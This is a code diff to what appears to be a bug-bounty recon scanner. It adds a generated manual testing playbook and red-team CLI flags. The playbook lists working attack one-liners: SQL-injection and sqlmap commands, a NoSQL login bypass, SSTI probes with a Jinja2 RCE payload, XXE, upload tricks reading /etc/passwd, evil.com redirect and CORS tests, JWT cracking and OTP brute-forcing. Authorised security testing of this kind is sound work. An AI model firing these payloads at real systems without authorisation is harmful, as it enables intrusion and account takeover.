+# error+boolean+time, MySQL/PG/MSSQL
+curl -sk "{base_url}/?{sample_p}=1'"         ; curl -sk "{base_url}/?{sample_p}=1' AND SLEEP(5)-- -"
+sqlmap -u "{base_url}/?{sample_p}=1" --batch --level 5 --risk 3 --random-agent --tamper=space2comment,between
+# NoSQL auth bypass (JSON body):
+curl -sk -X POST "{base_url}/api/login" -H 'Content-Type: application/json' \\
+  -d '{{"username":{{"$ne":null}},"password":{{"$ne":null}}}}'
+```
+
+### SSTI
+```bash
+# send each; a 49 / 7777777 in the response = engine hit
+for p in '{{{{7*7}}}}' '${{7*7}}' '<%= 7*7 %>' '#{{7*7}}' '{{{{7*"7"}}}}' ; do
+  curl -sk "{base_url}/?{sample_p}=$p"; echo; done
+# Jinja2 RCE: {{{{config.__class__.__init__.__globals__['os'].popen('id').read()}}}}
+```
+
+### XXE / file-upload / open-redirect / CORS / JWT / GraphQL
+```bash
+# XXE: POST an XML body with <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://$OOB/">]> — OOB confirms
+# Upload: swap Content-Type, double ext (x.php.jpg), magic bytes, SVG with <image href=file:///etc/passwd>
+# Open redirect: {base_url}/login?next=//evil.com  (then chain to OAuth redirect_uri for ATO)
+# CORS:  curl -sk -H "Origin: https://evil.com" -I "{base_url}/api/me"  → look for ACAO reflect + ACAC:true
+# JWT:   alg:none, HS/RS key confusion, kid path traversal; hashcat -m 16500 jwt rockyou.txt
+# GraphQL: POST {{"query":"{{__schema{{types{{name fields{{name}}}}}}}}"}} → map mutations → IDOR on node()
+```
+
+### Auth / MFA / rate-limit (your own test accounts)
+```bash
+# OTP brute (no rate limit): ffuf -w <(seq -w 000000 999999) -u {base_url}/api/verify-otp -X POST \\
+#   -H 'Content-Type: application/json' -d '{{"otp":"FUZZ"}}' -fc 400,429 -t 5
+# MFA workflow skip: after user+pass, go straight to /dashboard skipping /mfa/verify
+# password-reset: host-header injection → token in attacker-controlled link; token reuse/no-expiry
+```
+
+---
+
+## 4. Red-team chaining matrix (don't report the left column alone — build the chain)
+| Standalone (≈ nothing) | Chain with | Result |
+|---|---|---|
+{chain_rows}
+
+## 5. OOB-or-it-didn't-happen
+Every **blind** primitive (SQLi/SSRF/XXE/RCE/XSS) needs an out-of-band callback
+(interactsh / Burp Collaborator) before you believe it. A SQL-error string in a
+500 page is not proof — a callback is.
+
+## 6. Never submit alone (kills your validity ratio)
+Missing security headers · missing SPF/DKIM/DMARC · GraphQL introspection alone ·
+version banners w/o working CVE · clickjacking on non-sensitive pages · CORS `*`
+w/o creds exfil · logout/login CSRF · self-XSS · open-redirect w/o ATO chain ·
+rate-limit on non-critical forms · internal IP in error · weak ciphers · missing
+cookie flags alone.
+"""
+
+
+def generate_manual_playbook(result: "ScanResult", domain: str, base_url: str,
+                             scan_urls: list, tool_rows: list, out_path: Path):
+    out_path.write_text(_manual_md(result, domain, base_url, scan_urls, tool_rows),
+                        encoding="utf-8")
+
+
 def main():
     ap = argparse.ArgumentParser(
         description=f"bounty_recon.py v{VERSION} — Bug Bounty Passive Recon & Misconfiguration Scanner",
@@ -3544,6 +4049,12 @@ def main():
                     help="On 401/403 endpoints, try path-normalisation (dot-encoding / ..;) + X-Forwarded-* spoofs for a 200")
     ap.add_argument("--tls-downgrade",        action="store_true", dest="tls_downgrade",
                     help="Flag https endpoints that 3xx-redirect to cleartext http://")
+    ap.add_argument("--manual",               action="store_true",
+                    help="Write a per-target MANUAL testing playbook (one-liners, bypass matrix, chaining)")
+    ap.add_argument("--tools",                action="store_true",
+                    help="Audit installed offensive CLIs + print target-wired one-liners")
+    ap.add_argument("--redteam",              action="store_true",
+                    help="Red-team bundle: --full + --manual + all bypass modules + TLS-downgrade")
     ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules")
     # ── v4.0: profiles, concurrency, safety gate, output ──────────────────────
     ap.add_argument("--profile",              choices=["passive","safe","aggressive"], default=None,
@@ -3600,6 +4111,12 @@ def main():
         args.full = True
         args.active = True
 
+    # --redteam: full coverage + manual playbook + every bypass module
+    if args.redteam:
+        args.full = True
+        args.manual = args.tools = True
+        args.access_bypass = args.tls_downgrade = True
+
     # --full enables every module
     if args.full:
         args.nuclei = args.js = args.s3 = args.graphql = args.waf = True
@@ -3607,6 +4124,7 @@ def main():
         args.race = args.idor = args.lfi_xxe = args.wayback = args.param_mine = True
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
+        args.manual = args.tools = True
 
     # Configure the shared HTTP layer (connection pool, rate limit, retries, gate).
     # Unauthenticated by design: no cookies/session/auth headers are ever sent.
@@ -3645,6 +4163,11 @@ def main():
         print(f"\n{'='*55}\nbounty_recon.py v{VERSION} | {domain} | profile={prof}\n{'='*55}")
         if injection_on:
             print(f"⚠ Active/injection modules enabled: {', '.join(injection_on)} — authorised targets only")
+
+    # 0. External tool audit (needed for the manual playbook too)
+    tool_rows = check_external_tools(domain, org=(args.github_repo or "").split("/")[0])
+    if args.tools:
+        print_tool_audit(tool_rows)
 
     # 1. Subdomains
     if not args.no_subdomains:
@@ -4012,6 +4535,10 @@ def main():
 
     generate_markdown(result, md_path)
     console.print(f"\n📄 Markdown: {md_path}")
+    if args.manual:
+        mp = out_dir / f"{stem}_MANUAL.md"
+        generate_manual_playbook(result, domain, base_url, scan_urls, tool_rows, mp)
+        console.print(f"📄 Manual  : {mp}")
     if args.json:
         generate_json(result, jp)
         console.print(f"📄 JSON    : {jp}")
